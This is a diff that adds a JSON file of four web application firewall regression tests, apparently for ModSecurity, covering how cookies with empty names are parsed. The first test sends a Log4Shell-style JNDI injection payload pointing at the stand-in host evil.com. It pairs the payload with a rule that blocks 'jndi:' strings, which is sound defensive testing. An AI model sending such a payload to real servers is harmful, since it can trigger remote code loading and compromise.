@@ -1,0 +1,180 @@
+[
+  {
+    "enabled": 1,
+    "version_min": 300000,
+    "title": "REQUEST_COOKIES: cookie with an empty name (1/4) value reaches the rules",
+    "client": {
+      "ip": "200.249.12.31",
+      "port": 123
+    },
+    "server": {
+      "ip": "200.249.12.31",
+      "port": 80
+    },
+    "request": {
+      "headers": {
+        "Host": "localhost",
+        "User-Agent": "curl/7.38.0",
+        "Accept": "*/*",
+        "Content-Length": "0",
+        "Cookie": "lang=en; =${jndi:ldap://evil.example/a}"
+      },
+      "uri": "/?key=value",
+      "method": "GET",
+      "body": [
+        ""
+      ]
+    },
+    "response": {
+      "headers": {
+        "Date": "Mon, 13 Jul 2015 20:02:41 GMT",
+        "Content-Type": "text/html",
+        "Content-Length": "8"
+      },
+      "body": [
+        "no need."
+      ]
+    },
+    "expected": {
+      "http_code": 403
+    },
+    "rules": [
+      "SecRuleEngine On",
+      "SecRule REQUEST_COOKIES \"@contains jndi:\" \"id:1,phase:1,deny,status:403\""
+    ]
+  },
+  {
+    "enabled": 1,
+    "version_min": 300000,
+    "title": "REQUEST_COOKIES: cookie with an empty name (2/4) counted in REQUEST_COOKIES and REQUEST_COOKIES_NAMES",
+    "client": {
+      "ip": "200.249.12.31",
+      "port": 123
+    },
+    "server": {
+      "ip": "200.249.12.31",
+      "port": 80
+    },
+    "request": {
+      "headers": {
+        "Host": "localhost",
+        "User-Agent": "curl/7.38.0",
+        "Accept": "*/*",
+        "Content-Length": "0",
+        "Cookie": "lang=en; =x"
+      },
+      "uri": "/?key=value",
+      "method": "GET",
+      "body": [
+        ""
+      ]
+    },
+    "response": {
+      "headers": {
+        "Date": "Mon, 13 Jul 2015 20:02:41 GMT",
+        "Content-Type": "text/html",
+        "Content-Length": "8"
+      },
+      "body": [
+        "no need."
+      ]
+    },
+    "expected": {
+      "http_code": 403
+    },
+    "rules": [
+      "SecRuleEngine On",
+      "SecRule &REQUEST_COOKIES \"@eq 2\" \"id:1,phase:1,chain,deny,status:403\"",
+      "SecRule &REQUEST_COOKIES_NAMES \"@eq 2\" \"t:none\""
+    ]
+  },
+  {
+    "enabled": 1,
+    "version_min": 300000,
+    "title": "REQUEST_COOKIES: cookie with an empty name (3/4) blank before = and value offset",
+    "client": {
+      "ip": "200.249.12.31",
+      "port": 123
+    },
+    "server": {
+      "ip": "200.249.12.31",
+      "port": 80
+    },
+    "request": {
+      "headers": {
+        "Host": "localhost",
+        "User-Agent": "curl/7.38.0",
+        "Accept": "*/*",
+        "Content-Length": "0",
+        "Cookie": "lang=en;   =x"
+      },
+      "uri": "/?key=value",
+      "method": "GET",
+      "body": [
+        ""
+      ]
+    },
+    "response": {
+      "headers": {
+        "Date": "Mon, 13 Jul 2015 20:02:41 GMT",
+        "Content-Type": "text/html",
+        "Content-Length": "8"
+      },
+      "body": [
+        "no need."
+      ]
+    },
+    "expected": {
+      "http_code": 403,
+      "debug_log": "Target value: \"x\" \\(Variable: REQUEST_COOKIES:\\)"
+    },
+    "rules": [
+      "SecRuleEngine On",
+      "SecRule REQUEST_COOKIES \"@streq x\" \"id:1,phase:1,deny,status:403\""
+    ]
+  },
+  {
+    "enabled": 1,
+    "version_min": 300000,
+    "title": "REQUEST_COOKIES: cookie with an empty name (4/4) a piece with neither a name nor = adds nothing",
+    "client": {
+      "ip": "200.249.12.31",
+      "port": 123
+    },
+    "server": {
+      "ip": "200.249.12.31",
+      "port": 80
+    },
+    "request": {
+      "headers": {
+        "Host": "localhost",
+        "User-Agent": "curl/7.38.0",
+        "Accept": "*/*",
+        "Content-Length": "0",
+        "Cookie": "a=1; ; b=2"
+      },
+      "uri": "/?key=value",
+      "method": "GET",
+      "body": [
+        ""
+      ]
+    },
+    "response": {
+      "headers": {
+        "Date": "Mon, 13 Jul 2015 20:02:41 GMT",
+        "Content-Type": "text/html",
+        "Content-Length": "8"
+      },
+      "body": [
+        "no need."
+      ]
+    },
+    "expected": {
+      "http_code": 403
+    },
+    "rules": [
+      "SecRuleEngine On",
+      "SecRule &REQUEST_COOKIES \"@eq 2\" \"id:1,phase:1,deny,status:403\""
+    ]
+  }
+]
